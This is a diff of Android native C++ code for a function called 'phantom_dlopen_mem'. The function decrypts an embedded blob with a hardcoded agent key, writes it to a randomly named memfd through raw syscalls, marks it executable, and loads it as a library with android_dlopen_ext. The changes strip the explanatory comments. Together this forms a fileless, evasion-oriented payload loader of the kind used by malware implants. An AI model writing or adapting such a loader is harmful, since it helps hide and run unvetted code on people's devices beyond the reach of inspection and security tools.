@@ -10,8 +10,8 @@
 #include <cstdlib>
 #include <cstdint>
 #include <android/log.h>
-#include <android/dlext.h>   // for android_dlopen_ext, android_dlextinfo
-#include <sys/stat.h>        // for fchmod
+#include <android/dlext.h>
+#include <sys/stat.h>
 #include "syscall_raw.h"
 
 #define TAG "mfd"
@@ -20,9 +20,7 @@
 #define AGENT_KEY 0x4F2A9C1E5B8D7F33ULL
 #endif
 
-static uint64_t derive_key() {
-    return AGENT_KEY;
-}
+static uint64_t derive_key() { return AGENT_KEY; }
 
 static inline void splitmix(uint64_t* s) {
     uint64_t z = (*s += 0x9E3779B97F4A7C15ULL);
@@ -67,7 +65,6 @@ extern "C" void* phantom_dlopen_mem(const uint8_t* enc, size_t sz, const char* n
     }
 
     const char* mname = random_memfd_name();
-    // MFD_CLOEXEC (0x0001) | MFD_ALLOW_SEALING (0x0002)
     long fd_l = raw_syscall2(RS_MEMFD_CREATE, (long) mname, 0x0003);
     if (fd_l < 0) { free(dec); return nullptr; }
     int fd = (int) fd_l;
@@ -83,12 +80,9 @@ extern "C" void* phantom_dlopen_mem(const uint8_t* enc, size_t sz, const char* n
         off += (size_t) w;
     }
     free(dec);
-    // Reset file offset to 0 so the linker can read the ELF from the start
     raw_syscall3(RS_LSEEK, fd, 0, 0);
-    // Mark the memfd as executable
     fchmod(fd, 0755);
 
-    // Preferred: android_dlopen_ext with ANDROID_DLEXT_USE_LIBRARY_FD
     android_dlextinfo info;
     memset(&info, 0, sizeof(info));
     info.flags = ANDROID_DLEXT_USE_LIBRARY_FD;
